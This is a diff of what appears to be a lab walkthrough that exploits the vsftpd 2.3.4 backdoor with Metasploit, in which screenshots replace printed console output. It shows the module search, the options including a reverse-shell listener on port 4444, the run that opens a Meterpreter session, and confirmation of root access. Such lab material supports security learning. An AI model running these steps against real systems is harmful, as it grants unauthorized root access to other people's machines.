@@ -55,6 +55,7 @@ Launch the Metasploit console:
 ```bash
 msfconsole
 ```
+<img width="679" height="331" alt="metasploit(1)" src="https://github.com/user-attachments/assets/047ab993-d472-47bf-9295-e5b8f93e906f" />
 
 Search for a module matching the vulnerable service:
 
@@ -62,11 +63,8 @@ Search for a module matching the vulnerable service:
 msf > search vsftpd
 ```
 
-```
-# Name                                  Disclosure Date  Rank       Check  Description
-- ----                                  ---------------  ----       -----  -----------
-0  exploit/unix/ftp/vsftpd_234_backdoor  2011-07-03       excellent  Yes    VSFTPD v2.3.4 Backdoor Command Execution
-```
+<img width="690" height="135" alt="metasploit(2)" src="https://github.com/user-attachments/assets/939c5a26-8e0c-4a22-89f3-c2f889483791" />
+
 
 Select the module:
 
@@ -74,6 +72,7 @@ Select the module:
 msf > use 0
 msf exploit(unix/ftp/vsftpd_234_backdoor) > show options
 ```
+<img width="1280" height="455" alt="metasploit(3)" src="https://github.com/user-attachments/assets/a6da29de-000e-4820-a34e-a617fd9c60c8" />
 
 ### Configure the Module
 
@@ -90,14 +89,8 @@ Verify the final configuration:
 msf exploit(unix/ftp/vsftpd_234_backdoor) > show options
 ```
 
-```
-Name            Current Setting    Required  Description
-----            ---------------    --------  -----------
-RHOSTS          192.168.56.101     yes       The target host(s)
-RPORT           21                 yes       The target port (TCP)
-LHOST           192.168.56.102     yes       The listen address
-LPORT           4444               yes       The listen port
-```
+<img width="1280" height="477" alt="metasploit(4)" src="https://github.com/user-attachments/assets/a6f203d3-0dd3-4164-94a4-f96ae8a3bddc" />
+
 
 ### Run the Exploit
 
@@ -105,11 +98,8 @@ LPORT           4444               yes       The listen port
 msf exploit(unix/ftp/vsftpd_234_backdoor) > run
 ```
 
-```
-[*] Started reverse TCP handler on 192.168.56.102:4444
-[*] 192.168.56.101:21 - Backdoor has been spawned!
-[*] Meterpreter session 1 opened (192.168.56.102:4444 -> 192.168.56.101:42172)
-```
+<img width="583" height="97" alt="metasploit(5)" src="https://github.com/user-attachments/assets/62009ee0-5ca0-4c9c-9c17-365cd4e7ab32" />
+
 
 A Meterpreter session opens successfully.
 
@@ -121,6 +111,7 @@ Confirm the privilege level obtained:
 meterpreter > getuid
 Server username: root
 ```
+<img width="130" height="23" alt="metasploit(6)" src="https://github.com/user-attachments/assets/ec592332-574c-4b2c-abe8-7d1aaad2ce00" />
 
 The backdoor grants an immediate **root** shell — no privilege escalation required.
 
@@ -131,17 +122,8 @@ meterpreter > ls
 Listing: /
 ```
 
-```
-Mode              Size      Last modified          Name
-----              ----      -------------          ----
-040755/rwxr-xr-x  4096      2012-05-13 23:35:33     bin
-040755/rwxr-xr-x  4096      2012-05-13 23:36:28     boot
-040755/rwxr-xr-x  4096      2026-11-10 02:16:23     etc
-040755/rwxr-xr-x  4096      2010-04-16 16:16:56     home
-...
-040755/rwxr-xr-x  4096      2012-05-13 21:53:35     sbin
-040755/rwxr-xr-x  4096      2010-03-18 18:57:38     srv
-```
+<img width="613" height="341" alt="metasploit(7)" src="https://github.com/user-attachments/assets/5180c996-5ac3-404e-85f7-c906645781e0" />
+
 
 ## Summary
 
